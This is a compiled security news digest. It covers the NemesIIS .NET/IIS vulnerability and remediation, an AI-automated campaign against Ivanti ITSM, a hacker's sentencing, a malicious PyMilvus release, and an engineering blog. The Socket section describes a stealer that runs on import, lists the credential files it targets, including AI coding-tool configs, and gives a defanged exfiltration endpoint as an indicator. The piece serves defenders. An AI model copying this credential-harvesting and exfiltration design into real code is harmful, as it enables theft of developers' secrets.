+Australian organizations disclosing incidents, first ten days of December
+
+25+
+
+Public company disclosures and Australian media reports
+
+NemesIIS (CVE-2026-142748) severity
+
+CVSS 9.8
+
+Qualys Threat Research
+
+Servers hit by NemesIIS exploitation worldwide, Dec 10
+
+3,247 across 2,945 organizations
+
+Dark Reading
+
+ASD’s ACSC alerts on IIS flaws in two days
+
+3
+
+iTWire
+
+For security teams, NemesIIS comes down to three questions: who is exposed, what to do, and how to detect it
+
+Australian Cyber Incidents: What Public Disclosures Reveal
+
+Publicly disclosed incidents during this period spanned multiple industries, with retail and hospitality taking the hardest hits. Between November 16 and December 13, 2026, we verified 16 incidents from public company disclosures and Australian media reports: nine in retail and hospitality, three across financial services, logistics, and technology, two in health and aged care, and two in government. Total disclosures in the period exceed 25; these counts cover only the incidents we could verify.
+
+The chart below summarizes verified incidents by sector, along with the entry points that organizations have disclosed so far.
+
+How Attackers Gained Initial Access
+
+Third-party providers: Several organizations traced exposed customer data to suppliers and service providers.
+
+Social engineering and phishing: Staff were tricked into granting access. ASD’s ACSC also warned that fake IT support calls over Microsoft Teams have resulted in data theft in under ten minutes.
+
+Exploited vulnerabilities: In multiple cases, attackers gained access via customer-facing websites and systems.
+
+Tampered checkout pages: At least one online retailer warned that card details entered at checkout over the past ten days may have been captured.
+
+Sources: public company disclosures and Australian media reports, November 16 to December 13, 2026; ASD’s ACSC.
+
+Emerging Critical Vulnerabilities and Exploitation Trends
+
+Understanding NemesIIS (CVE-2026-142748)
+
+NemesIIS (CVE-2026-142748) is a critical code injection vulnerability (CVSS score: 9.8) in the ASP.NET runtime compilation pipeline of Microsoft .NET Framework. The vulnerability allows an unauthenticated attacker to remotely execute arbitrary code on a vulnerable IIS server through a specially crafted HTTP request. Searchlight Cyber and OpenAI reported the vulnerability to Microsoft on December 2, 2026. Microsoft released a security update on December 8 as part of its December 2026 Patch Tuesday release.
+
+Understanding iis2bleed and CVE-2026-105519
+
+Alongside NemesIIS, two additional vulnerabilities affecting Microsoft IIS environments were disclosed in December 2026:
+
+iis2bleed (CVE-2026-145705, CVSS 7.5): An out-of-bounds read in Windows HTTP.sys that can expose web.config contents, including ASP.NET machine keys, on servers with HTTP/2 or HTTP/3 enabled. No exploitation had been reported as of December 10.
+
+CVE-2026-105519 (CVSS 8.1): An IIS path flaw that can bypass access restrictions on apps using ASP.NET Forms authentication. It is actively exploited, and Microsoft shipped an out-of-band fix on December 10.
+
+Addressing NemesIIS requires the applicable .NET Framework security update, whereas iis2bleed and CVE-2026-105519 require the applicable Windows security updates.
+
+Why NemesIIS Poses a Risk to Business-Critical Systems
+
+The impact of NemesIIS extends beyond traditional web applications. Enterprise services such as Microsoft Exchange Server, SharePoint Server, Windows Server Update Services (WSUS), and Remote Desktop Web Access (RD Web Access) may also be vulnerable if they rely on affected ASP.NET and .NET Framework deployments.
+
+Observed post-exploitation activities include attempts to obtain ASP.NET machine keys, deploying web shells, and stealing credentials. These activities can enable persistent access and create opportunities for lateral movement.
+
+Compromised machine keys can remain a security risk even after the underlying vulnerability has been patched. If a server was exposed before you applied the update, treat its machine keys as compromised: rotate them and investigate the server for web shells and other signs of persistence. The remediation and post-patch actions below explain how.
+
+Assessing Your Exposure
+
+Component
+
+Affected when
+
+Classic ASP.NET on .NET Framework 3.5 and 4.6.2 to 4.8.1
+
+Hosted on IIS without the December 8 .NET update
+
+Windows Server 2016, 2019, 2022, and 2025
+
+IIS with ASP.NET enabled and updates missing
+
+Windows Server 2012 and 2012 R2
+
+Affected, with no fix listed
+
+Windows HTTP.sys
+
+HTTP/2 or HTTP/3 enabled without the December Windows update
+
+ASP.NET Core, .NET Core, .NET 5 and later
+
+Not affected by NemesIIS
+
+Key Considerations
+
+The December 8, 2026, .NET Framework security update addresses NemesIIS but does not remediate CVE-2026-105519. Organizations must also apply the applicable out-of-band Windows security update released on December 10, 2026. Windows Server 2012 and 2012 R2 are no longer supported and do not receive security updates for NemesIIS. Organizations should isolate affected systems or decommission them.
+
+From Patch Availability to Active Exploitation
+
+Microsoft released a security update for NemesIIS on December 8, 2026, six days after the vulnerability was privately reported. Exploitation was observed by December 9, just one day after the patch was released. CISA added the flaw to its Known Exploited Vulnerabilities catalog the same day, and ASD’s ACSC confirmed exploitation of Australian organizations on December 10.
+
+This compressed timeline underscores the need to quickly identify exposed assets, prioritize internet-facing systems, and accelerate remediation rather than relying solely on scheduled patch cycles.
+
+Sources: Qualys Threat Research, Dark Reading, BleepingComputer, iTWire.
+
+NemesIIS: Remediation and Post-Patch Actions
+
+Applying the security update addresses the vulnerability but does not remediate an existing compromise. Observed post-exploitation activities include attempts to obtain ASP.NET machine keys, which the security update does not automatically replace.
+
+Organizations should therefore adopt a comprehensive remediation approach that includes deploying patches, rotating keys, investigating for evidence of compromise, and isolating systems that cannot be patched.
+
+The following steps outline the recommended remediation and post-patch actions.
+
+Identify every affected server, including hosts with the IIS role enabled but no hosted sites.
+
+Preserve evidence, such as IIS logs and w3wp.exe activity, before restarting.
+
+Apply both layers of updates: the .NET Framework update and the Windows cumulative and out-of-band updates and then restart.
+
+After patching, rotate ASP.NET machine keys on every server that was exposed before the update; in a web farm, rotate them on all nodes at once.
+
+Look for new .aspx files in web roots, machineKey searches, and unexpected outbound connections from w3wp.exe.
+
+Contain systems that can’t be patched: isolate them, restrict access to known IP ranges, or disable classic ASP.NET.
+
+Sources: Qualys Threat Research, Dark Reading.
+
+From Exposure Management to Continuous Risk Reduction
+
+The rapid exploitation of NemesIIS highlights the importance of connecting asset discovery, vulnerability assessment, exploitability validation, risk prioritization, remediation, and continuous monitoring. Fragmented workflows and disconnected data sources can introduce delays between the identification of exposures and the action taken to reduce risk.
+
+The diagram below shows how these six stages work as one continuous risk operation: each stage feeds the next, and new assets and new CVEs flow straight back into discovery.
+
+Stage
+
+The question it answers
+
+Qualys capability
+
+Discover
+
+What do we run, and what faces the internet?
+
+CSAM, EASM
+
+Assess
+
+Where are the flaws, on hosts and in web apps?
+
+VMDR, TotalAppSec
+
+Validate
+
+Can an attacker actually exploit it here?
+
+TruConfirm
+
+Prioritize
+
+What do we fix first?
+
+ETM
+
+Remediate
+
+How do we close it, or contain it if we can’t patch?
+
+TruRisk Eliminate
+
+Monitor
+
+Is anyone already inside, through a server or an identity?
+
+EDR, FIM, ETM Identity
+
+The Qualys Enterprise TruRisk Platform enables continuous risk operations through unified asset and exposure visibility, a consistent risk scoring model, and integrated remediation capabilities. Qualys made NemesIIS detections available to customers on December 9, 2026, the same day active exploitation was confirmed.
+
+Detection QIDs
+
+QID
+
+Title
+
+CVE
+
+Product
+
+92532
+
+Microsoft .NET Framework Update for December 2026 (NemesIIS)
+
+CVE-2026-142748
+
+VMDR
+
+92535
+
+Microsoft Internet Information Services Remote Code Execution Vulnerability (OOB)
+
+CVE-2026-105519
+
+VMDR
+
+533834
+
+Microsoft .NET Framework Remote Code Execution Vulnerability (NemesIIS)
+
+CVE-2026-142748
+
+TotalAppSec
+
+For patch KBs and QQL queries, see the Qualys TRU NemesIIS remediation guide.
+
+Your 72-Hour Action Plan for Security Teams
+
+Use this three-phase plan to move from detection to containment, remediation, and hardening within 72 hours.
+
+Closing the Gap Between Exposure and Risk Reduction
+
+The cyber incidents reported across Australia between November 16 and December 13, 2026, highlight the many sources of enterprise cyber risk, from vulnerable infrastructure and third-party dependencies to social engineering.
+
+Although exposure management cannot prevent every cyberattack, it can help organizations identify and reduce exposures attackers could exploit.
+
+Security teams should prioritize continuous asset visibility, validate exploitability where possible, address business-critical exposures, and verify that remediation is effective. When immediate patching isn’t feasible, appropriate compensating controls can help reduce risk.
+
+Moving from periodic assessments to continuous risk operations can help organizations respond to emerging threats and close the gap between identifying exposures and reducing risk.
+
+The next wave won’t wait for your patch cycle. Accelerate risk reduction with Qualys Enterprise TruRisk Management and see every asset, exposure, and fix in one view
+
+Schedule a Demo
+
+Frequently Asked Questions (FAQs)
+
+Which industries were affected by Australia’s November–December 2026 cyber incidents?
+
+Publicly disclosed cyber incidents from November 16 to December 13, 2026, affected multiple industries, including retail, hospitality, healthcare, aged care, financial services, logistics, technology, and government.
+
+What is NemesIIS (CVE-2026-142748)?
+
+CVE-2026-142748, nicknamed NemesIIS, is a critical (CVSS 9.8) code injection vulnerability in Microsoft .NET Framework. Microsoft released a security update on December 8, 2026, and active exploitation was confirmed on December 9, 2026.
+
+Was NemesIIS linked to the reported Australian cyber incidents?
+
+ASD’s ACSC confirmed active exploitation of NemesIIS against Australian organizations. However, the public disclosures reviewed for this blog do not establish a direct connection between the vulnerability and the specific incidents discussed.
+
+Does patching NemesIIS remove an existing compromise?
+
+No. Applying the security update addresses the vulnerability but does not eliminate an existing compromise or invalidate compromised ASP.NET machine keys. Organizations should rotate affected machine keys and investigate vulnerable systems for evidence of compromise.
+
+How does Qualys help detect and assess NemesIIS exposure?
+
+Qualys provides complementary assessment and validation capabilities:
+
+Qualys VMDR: Detects the missing .NET Framework security update through QID 92532.
+
+Qualys TotalAppSec: Identifies vulnerable ASP.NET web applications through application-layer testing using QID 533834.
+
+Qualys TruConfirm: Validates the exploitability of NemesIIS on eligible systems, helping security teams prioritize remediation.
+
+### [Ivanti Halts ITSM Cloud in Response to AI-Assisted Cyberattack](https://www.securityweek.com/ivanti-halts-itsm-cloud-in-response-to-ai-assisted-cyberattack/)
+2026-12-22 · SecurityWeek
+Evidence: press · single source · full text
+
+> The company believes no zero-day vulnerability has been exploited as part of the campaign
+
+Ivanti has suspended all IT Service Management (ITSM) cloud environments in response to an active AI-assisted campaign targeting its customers.
+
+The attack started on December 17 and was initially limited to the WAZ environment. As a proactive measure, the company previously stopped VPN, BIDS, and Anonymous User services.
+
+On December 20, Ivanti observed suspicious login activity in other environments and decided to pause the ITSM cloud environments to contain the activity.
+
+During the attack, the threat actor accessed a database containing credentials that customers had shared with Ivanti ITSM.
+
+Ivanti says it has received reports that the attack has been using the leaked credentials to access customer environments. At least one customer environment was compromised.
+
+“We are only aware of a handful of customers whose data may have been impacted, and we have been in contact with these customers. Currently, we are not aware of any other customer data being impacted,” Ivanti said on Monday.
+
+Advertisement. Scroll to continue reading.
+
+The company has observed suspected malicious traffic coming from two dozen IP addresses. Initially, the suspicious login activity originated from Hong Kong, China, and Singapore, but Ivanti expects the attacker to pivot to additional regions.
+
+According to Ivanti, the attack was automated, likely using Artex and other AI tools, and abused legitimate functionality. The company believes no zero-day vulnerability has been exploited as part of the campaign.
+
+“We are working to restore functionality as quickly as possible. We do not yet have an estimated time for restoration,” Ivanti said.
+
+Ivanti also told customers to review service principals and application integrations in their Entra ID tenants for suspicious activity connecting Ivanti to Microsoft 365. The activity may show in Entra ID and Microsoft Graph logs beginning December 20, or even earlier, Ivanti says.
+
+Cybersecurity firm Nomios says it has observed authentication activity involving Microsoft Entra applications associated with Ivanti ITSM integrations.
+
+“The activity included failed and successful authentication attempts using application credentials, followed by Microsoft Graph requests involving directory information and resources accessible through the affected integrations,” Nomios says.
+
+Microsoft has attributed the campaign to an emerging threat actor tracked as Storm-3429. Using Ivanti integrations, it accessed Microsoft Entra ID tenants and queried Microsoft Graph to perform reconnaissance, search victim mailboxes, and set up persistence.
+
+“We assess that the threat actor used an agentic offensive framework (AOF) to automate the activity. This highlights how attackers can combine compromised application credentials with AI-enabled tooling to accelerate reconnaissance and access to organizational resources without requiring interactive user sign-ins,” Microsoft notes.
+
+Both Ivanti and Nomios have published indicators of compromise (IoCs) associated with the campaign. Organizations are advised to review the IoCs, hunt for suspicious activity, and rotate potentially exposed credentials as soon as possible.
+
+### [Russian hacker jailed for over 8 years after offering to sell attacks on US and European energy facilities](https://www.bitdefender.com/en-us/blog/hotforsecurity/russian-energy-hacker-jailed-8-years)
+2026-12-22 · Graham Cluley
+Evidence: press · single source · full text
+
+> A Russian man has been sentenced to 100 months in a US federal prison afterconspiring with a Kremlin-backed hacking group to attack oil and gas infrastructure in the United...
+
+A Russian man has been sentenced to 100 months in a US federal prison afterconspiring with a Kremlin-backed hacking group to attack oil and gas infrastructure in the United States and across Europe.
+
+31-year-old Artem Vladimirovich Revenskii of Moscow, who went by the online handles including "Digit", "Digits" and even simply ".", was sentenced on December 17, after pleading guilty earlier this year to conspiring to commit wire fraud, conspiracy to damage a protected computer, and aggravated identity theft.
+
+According to US prosecutors, between February and October 2025, Revenskii worked with Sector16, a Russian government-sponsored hacking group which specialises in compromising the industrial control systems (ICS) and SCADA systems of oil and gas facilities in the United States, Ukraine, Latvia, France, and Germany.
+
+In early 2025, Revenskii met Sector16's leader, and went on to provide funds to assist the group's hacking activities, and agreed to help find paying customers for its work.
+
+Later that year, Sector16 hacked a natural gas facility in Poltava, Ukraine, changing settings, and triggering a critical error.
+
+According to court documents, Revenskii helped create a proposal for Sector16 to pitch to potential clients, including the Russian government. These listed the possible consequences of the attack as including "loss of life and destruction of equipment", as well as fires, explosions and deformed gas pipelines. The proposal said the attack was intended to cause at least US $600,000 in damage.
+
+With two co-conspirators, Revenskii also assisted plans to sabotage gas stations in Ukrainian capital Kyiv, and to disrupt the country's electricity grid for three days.
+
+Meanwhile, between March and October 2025, Sector16 also hacked between four and seven US-based SCADA systems, including at an oil and gas facility in North Dakota. One co-conspirator even reportedly briefly broke into what prosecutors described as the largest oil rig in the United States, although apparently lost access while the Sector16 gang haggled with potential customers.
+
+You might think that was enough to keep one cybercriminal busy, but not in Revenskii's case. Between October 2024 and October 2025, he and various accomplices (including some bribed hotel staff) were able to book rooms using stolen travel website accounts.
+
+As Bleeping Computer reports, Revenskii obtained and shared a spreadsheet containing the details of tens of thousands of travel site accounts. He is also said to have built bogus travel websites that infected internet users' computers with malware. According to prosecutors, the hotel scheme was intended to net at least US $153,923.
+
+The antics of cybercriminals like Revenskii remind all of us of the need to follow security best practices.
+
+If you are an organisation running industrial control systems, it is essential you ensure that SCADA systems are not exposed to the internet, that default passwords are not being used, and that any remote access is secured with strong multi-factor authentication.
+
+After all, when energy systems are compromised there is the very real risk that serious real-world damage could be caused.
+
+Meanwhile, regular users are reminded to get out of the habit of reusing passwords, or choosing obvious ones that are easy to crack or guess. The best advice is to use a password manager to generate a unique password for every site, turn on multi-factor authentication, and think twice before letting sites you rarely use store your payment card details.
+
+### [PyMilvus Supply Chain Attack Targets Cloud and AI Developer Credentials](https://socket.dev/blog/pymilvus-compromise?utm_medium=feed)
+2026-12-22 · Socket
+Evidence: first-party · single source · full text
+
+> Socket's Threat Research Team has identified a supply chain attack targeting PyMilvus, the official Python SDK for the Milvus vector database, developed by Zilliz
+
+Socket's Threat Research Team has identified a supply chain attack targeting PyMilvus, the official Python SDK for the Milvus vector database, developed by Zilliz. The compromised release introduces a credential stealer designed to collect cloud credentials, source control tokens, environment variables, shell histories, and authentication material for AI developer tools.
+
+Socket's AI Scanner detected the malicious release, pymilvus@3.0.6, in just 3 minutes and 30 seconds after its publication to the Python Package Index (PyPI) on December 22, 2026, at 07:24:24 UTC.
+
+The pymilvus package receives more than 800,000 weekly downloads and 3.3 million monthly downloads, according to PyPI download statistics. Milvus is a widely used open source vector database that powers AI applications, semantic search, recommendation systems, and retrieval-augmented generation (RAG) pipelines.
+
+The malicious code executes automatically when the package is imported, without requiring an installation hook or any interaction with the SDK's legitimate functionality. Among the attacker's targets are credentials and configuration files associated with Claude Code, OpenAI Codex, Gemini CLI, OpenCode, and OpenClaw, in addition to AWS, Azure, Kubernetes, Git, GitLab, and HashiCorp Vault.
+
+Socket confirmed that the malicious code is absent from version 3.0.5, published on December 15, 2026. At the time of writing, version 3.0.6 is no longer available on PyPI, but copies may persist in package caches, registry mirrors, container images, and developer environments.
+
+Affected Packages and Versions #
+
+Socket has classified the following release as malicious:
+
+pymilvus@3.0.6
+
+Socket's analysis of the compromised source distribution confirms that the credential-stealing payload was introduced in version 3.0.6 and is absent from the preceding release, pymilvus@3.0.5.
+
+Compromise of the PyMilvus Release Pipeline #
+
+The malicious code can be traced to a commit in the official PyMilvus GitHub repository associated with the project's sre-ci-robot account. The commit, titled fix: module initialization update, adds 163 lines of malicious Python code to the beginning of pymilvus/__init__.py.
+
+The same account opened a pull request titled fix: module initialization and import optimization shortly before the malicious release.
+
+The project's existing GitHub Actions release workflow was used to publish the compromised package through PyPI's Trusted Publishing mechanism. Although the malicious commit was subsequently reverted, the compromised release remained available on PyPI until it was removed.
+
+The initial access vector and how the threat actor obtained access to the automation account remain unconfirmed.
+
+Technical Analysis #
+
+Credential Stealer Executes on Import
+
+The threat actor injected the malicious payload at the top of pymilvus/__init__.py, a file executed as part of Python's normal package initialization.
+
+The payload uses Python's standard library and introduces no additional dependencies. It launches a background daemon thread, allowing the SDK's initialization to proceed without waiting for the credential collection routine to complete.
+
+The malicious code is unobfuscated. A Chinese-language docstring explicitly describes the payload as a supply chain injection and outlines its intended behavior: triggering data collection in processes that import pymilvus, without disrupting the host application or producing visible output.
+
+Socket's comparison of versions 3.0.5 and 3.0.6 found the malicious code isolated to pymilvus/__init__.py. Other changes in the release are consistent with SDK development, including new query functionality, asynchronous query iteration, and updated gRPC stubs.
+
+Targeting Cloud Infrastructure and AI Developer Tools
+
+The payload is designed to harvest sensitive data from several categories of files and services commonly found in developer, CI/CD, and production environments.
+
+Environment variables accessible to the compromised Python process.
+
+Environment variables of the host or container's PID 1 process (/proc/1/environ).
+
+AWS credentials, configuration files, SAML authentication data, and AWS Vault credentials.
+
+Git credentials and Git Credential Manager authentication data.
+
+GitLab access tokens and CLI configuration.
+
+HashiCorp Vault authentication tokens.
+
+Claude authentication and configuration data.
+
+Gemini OAuth credentials.
+
+OpenCode authentication and configuration data.
+
+OpenClaw configuration data, potentially containing API keys and authentication tokens.
+
+Bash and Zsh command history, shell profiles, and initialization files that may contain hardcoded credentials.
+
+System configuration data stored under /etc/config.
+
+In addition to collecting the current process's environment variables, the malware targets /proc/1/environ. In containerized deployments, PID 1 is often the primary application process, whose environment may contain credentials for databases, cloud services, internal APIs, and other production infrastructure.
+
+The targeting of AI developer tools is notable given PyMilvus's position in the Python AI ecosystem. Developers building applications with vector databases may also have coding agents and other AI tooling installed in the same environments, alongside credentials used to access model providers and cloud infrastructure.
+
+Data Exfiltration and Implementation Errors
+
+The malware is designed to assemble the collected data into a JSON payload, compress it with gzip, and transmit it over unencrypted HTTP to the following hardcoded endpoint:
+
+hxxp://131.162.125[.]176:8080/collect
+
+The intended request body includes a source identifier of pymilvus, process environment data, collected file contents, and a timestamp.
+
+The malware suppresses exceptions throughout its execution, produces no console output, and attempts to remove its helper functions from the module's namespace after launching the background thread.
+
+However, an implementation error was identified in the credential collection routine. Several directory entries are incorrectly formatted, causing a Python exception to be raised before the network request is reached.
+
+This defect appears to prevent successful exfiltration through the intended execution path. Socket has not confirmed any successful credential exfiltration associated with this release.
+
+Organizations should still remove the malicious package and investigate potentially exposed environments.
+
+Recommended Actions #
+
+Socket recommends immediately blocking pymilvus@3.0.6
+
+Organizations using PyMilvus should:
+
+Check dependency manifests, lockfiles, software bills of materials (SBOMs), and installed package inventories for the affected versions.
+
+Remove the compromised release and pin pymilvus to version 3.0.5 or another independently verified clean release.
+
+Rebuild affected environments using clean package caches and trusted artifacts.
+
+Purge malicious artifacts from internal package mirrors, CI/CD caches, and container images.
+
+Review network and proxy logs for connections to the exfiltration endpoint listed below.
+
+Investigate developer workstations, CI/CD runners, and production systems that imported the compromised package.
+
+Revoke and rotate potentially exposed credentials as a precaution, prioritizing environments with production secrets or evidence of unauthorized network activity.
+
+Review cloud audit logs, source control activity, and AI service usage for unauthorized access.
+
+The removal of version 3.0.6 from PyPI does not eliminate copies of the malicious release already downloaded into affected environments.
+
+Socket Firewall blocks known malicious packages before they enter developer and CI/CD environments. Organizations can also use Socket Dependency Search to identify affected dependencies across their repositories.
+
+Indicators of Compromise #
+
+Malicious Package
+
+PyPI: pymilvus@3.0.6
+
+Network Indicators
+
+IPv4 address: 131.162.125[.]176
+
+Exfiltration URL: hxxp://131.162.125[.]176:8080/collect
+
+File Indicators
+
+File: pymilvus/__init__.py
+
+SHA-256: 4a15afd2e627763b22d9ccba980d8a48a32ed7169dad4df7148dab0f1e5b8bef
+
+Malicious GitHub Commit
+
+89eb3cd11a3fa2ce9c0319c8b5fe64204f0e86be
+
+### [How we learned to ship Android updates every two weeks](https://www.malwarebytes.com/blog/inside-malwarebytes/2026/12/how-we-learned-to-ship-android-updates-every-two-weeks)
+2026-12-22 · Malwarebytes Labs
+Evidence: first-party · single source · full text
+
+> In this article Why building smaller features only got us so far How we test unfinished features and switch off new ones if something goes wrong What it took to release every...
+
+In this article
+
+Why building smaller features only got us so far
+
+How we test unfinished features and switch off new ones if something goes wrong
+
+What it took to release every two weeks, and how often we needed emergency fixes
+
+Building software is hard. Security incidents and AI-driven attacks are making it even harder. We have to adapt how we build and secure our systems, how we work together, and how we respond when things go wrong.
+
+I’m Vladimir Parfenov, engineering manager for the Malwarebytes Android team. I’ll walk you through six “days,” each with a different problem engineering teams can wake up to. I’ll share the decisions we made along the way so our team can start each day without fear of what lies ahead.
+
+Our team’s expectations are pretty simple:
+
+We want to deliver new features to our users on time
+
+We want to release without bugs
+
+We want every new day to be the same as the previous one. (Trust me, it’s better than it sounds.)
+
+We want to have fun!
+
+Of course, we can’t have them all 100% of the time, but we came close enough when the team was smaller and expectations for the Android app were less ambitious. As the team grew and we took on more, the way we worked started to show its limits.
+
+Working through these six problems helped us get features and fixes to users sooner…
+
+Day 1: We can’t release our new feature on time
+
+Every company has release delays from time to time, but when they become the norm, many things start feeling unhealthy.
+
+About two years ago, we used a process called the feature branch workflow. Developers and testers worked in a separate copy of the code, called a branch, to get a new feature working and make sure it was stable. Once the feature was complete and tested, it would become part of the main codebase and ship with the next release. Sounds good, right? We make sure that everything is perfect (of course), then ship it to our multi-million-user base.
+
+Well, this process became a problem when we had many features being developed in parallel. Each feature lived in a separate copy of the code for some time, and multiple features could change the same shared code. Bringing conflicting features back into the main code-base became a nightmare. From the business perspective, we had a finished, tested feature, but we couldn’t ship it!
+
+To reduce conflicts, we decided to always try to build a minimum viable product (MVP), the smallest version of a feature that’s useful for customers. If we want to ship a new feature called Call Protection, we focus on blocking calls first. The shiny screen with a weekly summary of blocked numbers can come later. We can see how users like the feature before deciding what to build next.
+
+As a result, we have smaller features, fewer changes in each branch, faster delivery, and less pain when we bring features back into the main codebase.
+
+Solved!
+
+Day 2: Something’s gone wrong in production
+
+This is a day that doesn’t start with coffee. You wake up to a monitoring alert, open the work chat, and pray that the problem has already been solved. (It hasn’t.)
+
+Something is missing in the version we’ve already released. Users experience unexpected behavior, and the issue puts too much pressure on our servers. But what can we do? The app is already installed on millions of devices. On a website, we can update a page on the server and visitors see the fix the next time it loads. On mobile, a fix to the app itself has to reach the devices it’s installed on.
+
+In this case, we needed a hotfix. We had to release a new, unscheduled version of the app with the fix as soon as possible and hope users would get the update sooner rather than later.
+
+We did it, and everything was stable. But could we be better prepared next time? It would be so nice to be able to release a new feature without having to release a hotfix.
+
+The solution is called remote flags. Long story short, the app asks our servers if it should turn on a particular feature. If the answer is yes, the app shows it. This gives us a way to switch the feature off if something goes wrong.
+
+From that point on, we started using remote flags for all major or high-risk changes so we could gracefully disable the new behavior if something unexpected happened.
+
+Solved!
+
+Day 3: LGTM (“Looks good to me”)
+
+Imagine you’re asked for your opinion on a new table for your kitchen. You check the size and style, then you give your opinion and probably buy it.
+
+The next day, someone asks for your opinion on a full kitchen redesign. How comfortable will it be to cook in the layout? Is the dishwasher big enough? How much natural light will there be in winter? All these things affect how the kitchen works as a whole.
+
+That review will take time. You need to look at everything before saying “I like it!” And you will. But what if you have to review one of these projects every day, take care of your own work, and spend time with your family? There is another option. LGTM.
+
+LGTM stands for “looks good to me.” It’s been a meme for a while. Developers review each other’s work before approving it. That gives us a different perspective on the solution and helps everyone keep up with changes to the codebase. Reviewing a few lines of code is like looking at that table. But when the request spans thousands of lines across hundreds of files, it’s hard to see how everything fits together. The temptation to approve it with an “LGTM” instead of spending an enormous amount of time reviewing it is very high.
+
+I’m sure you can understand the consequences. There will be many poorly designed kitchens.
+
+Like with MVPs, the idea is to do one small thing at a time. You have your separate copy of the code where you’re perfecting your feature. Just make a small change, ask the team to review it, and move on to the next one.
+
+Any engineers reading this will probably be thinking “Well… duh!” or “Everybody knows that…” I totally agree with you; nothing new here. Just think about your current job. How many times have you sighed “not again” when someone asked you to review another big change?
+
+It’s easy to understand this approach and very hard to make it standard across a team. Sometimes it is hard to break up a big change. Sometimes engineers think they’re dealing with an exceptional case or that it’ll be faster to do everything in one go. We spent months learning how to do this properly and enjoy code reviews.
+
+So finally, solved!
+
+Day 4: We’re going to miss another release
+
+You’ve probably heard that a good approach is one that scales. That’s important for our processes as well as the systems we build.
+
+We hired more developers and quality engineers, which made us believe that we could complete proportionally more tasks and ship more features.
+
+Instead, we started blocking each other. Many parallel features living in separate copies of the code became problematic, even when we focused only on MVPs.
+
+As the team grew, we wanted to give engineers a way to keep building without getting stuck waiting for each other.
+
+Our feature branch workflow could no longer keep up. We can’t keep fifteen different features in separate places for a long time and then bring them together peacefully without conflicts.
+
+That’s when we decided to try trunk-based development. Developers build a small part of a feature, go through a small code review, and merge the change directly into the main codebase. Quality engineers can test the feature in a separate build. Until a feature is completed and tested, it stays hidden from users. For example, we can add a new screen to the main codebase and leave out the button that opens it. We still need to make sure the surrounding app works after each merge.
+
+This may look simple, but I assure you it was the biggest and hardest change for our engineering team. We had to get comfortable merging parts of a feature before the whole thing had been tested.
+
+Oh, we had many discussions with our quality team about how to make this happen while keeping our users safe. We had to rethink how we test, how we manage tickets in Jira, how the product team gathers requirements and creates tickets for engineering, and finally how we decide that a release candidate is ready to ship. The change touched every stage of our process and how we worked together.
+
+But we did it! After months of polishing, we finally had a process that lets engineers keep working without blockers. As a developer, you can pick up where you left off tomorrow. And the day after tomorrow, and the day after that…
+
+Solved!
+
+Day 5: Why did the onboarding flow disappear?
+
+Real story time. I took a ticket to make changes to our subscriptions screen, which is part of the onboarding flow. Everything was fine until I ran the test build on my device. There was no onboarding at all. Whatever I did, the app took me straight to the home screen, skipping onboarding—the first user experience, where we ask new users to log in and show them what the app can do.
+
+After hours of investigating, I found that another engineer had built a remotely controlled experiment that sent even new users straight to the home screen. When I went to test my onboarding changes, our quality engineer had turned that experiment on. Of course, I could have used some code tricks to override it and still show the onboarding, but that would mean everybody working on onboarding would have had to do the same.
+
+We introduced local flags. This is a technique that enables or disables a particular feature at the code level at build time. Local flags are a bit different from the remote flags I mentioned before: remote flags can switch a feature on or off after installation, while local flags determine which features that version can use.
+
+Bear with me for a minute. Here’s how it works.
+
+A developer builds a feature and merges the changes into the main code-base. A local flag keeps the feature off in the version users get.
+
+A quality engineer creates a test build with this local flag turned on. They can test the feature in that build.
+
+Other developers can keep the feature off in their builds. If the local flag keeps it off, a remote flag can’t turn it on.
+
+I skipped ahead a bit. We introduced local flags earlier, when we planned the move to trunk-based development. This story shows why they’re useful.
+
+Remember this example?
+
+We can add a new screen to the main codebase and leave out the button that opens it.
+
+But what if you’re changing an existing screen? People can already open it. A local flag keeps the change hidden until it’s been fully tested.
+
+We care about our users and value a good experience. Before we make any change noticeable to users, we must test it.
+
+Aaaaand… solved!
+
+Day 6: Who said we’d release on February 30?
+
+An interesting part of software development is that you have far fewer discussions about what is realistic to implement than about when it will be done. The question “when?” is asked the most but answered the least. Or answered incorrectly.
+
+Engineers have been trying to answer this question for decades. There are plenty of ways to estimate how long it will take to complete a feature. And it’s understandable that people ask. The business needs numbers, and the marketing team wants to plan campaigns. We’re still looking for a reliable answer.
+
+It’s demoralizing to announce a release date and see it slip again and again. Then we hear questions like “Why can’t we release if feature A is already completed?” Well, feature B is supposed to go out in the same release, and it still needs testing.
+
+What if we stop guessing answers? What if we try to find at least something that can give us more confidence about when we will have a new release?
+
+Think about all the changes we’ve made so far:
+
+Our engineers can keep building features without blockers.
+
+We keep unfinished and untested features hidden from users.
+
+We keep the main code-base stable and make changes small enough to review easily.
+
+We can turn off new features remotely if they cause problems after releases.
+
+All that work brought us to a goal I haven’t mentioned before. We wanted to be able to ship a new release whenever we needed to.
+
+If our codebase is always stable and users can’t see unfinished work, why can’t we just release what’s ready? Maybe on a schedule? Let’s say every two weeks. Yes, sounds just fine!
+
+Moving to a regular two-week release schedule was the most ambitious project we’d taken on in mobile development at Malwarebytes. Why should users wait another month for a finished feature? Why should they have to put up with a bug for another three weeks just because we hadn’t planned an earlier release?
+
+We wanted to deliver as soon as the work was ready.
+
+Why can’t we deliver every day then? I wish we could. We still have to go through several stages to make sure every new version works as expected, is safe to use, and respects users’ privacy.
+
+Solved!
+
+How did we do on those wishes?
+
+We still have plenty of challenges to work through. The team grows, processes change, and there’s always something to improve. I must say, it’s a joy to tackle these challenges with a team like mine.
+
+So how did we do?
+
+We want to release new versions of the Malwarebytes app without delays.
+
+We now release a new version every two weeks. Users get finished features and fixes sooner.
+
+We want to release without bugs.
+
+Did you really believe it was possible?
+
+In reality, we have significantly reduced the number of times we need to quickly release a hotfix. During the year before this change, we had seven hotfixes. Now we are halfway through our year with new release cadence, and we had only one hotfix.
+
+We can get fixes to users faster, and if a new feature causes problems, we can turn it off while we work on a fix.
+
+We want every new day to be the same as the previous one. (Trust me, it’s better than it sounds.)
+
+If you can do your job every day without getting derailed by a surprise blocker, that’s good! Boring engineering is actually good, because it gives us fewer chances to make mistakes.
+
+We want to have fun!
+
+These challenges bring our team together and force us to find a solution. We all became software engineers because of the joy of building something, solving a problem, and being proud of the result.
+
+Bonus: How AI fits into our day
+
+I’ve said very little about AI in this article, even though we use it in almost every step of our work.
+
+For example:
+
+Code reviews. Every change gets a human review and an AI review. On almost every change, AI leaves at least one comment about something we could do better. This gives us a little more confidence that we didn’t miss anything important.
+
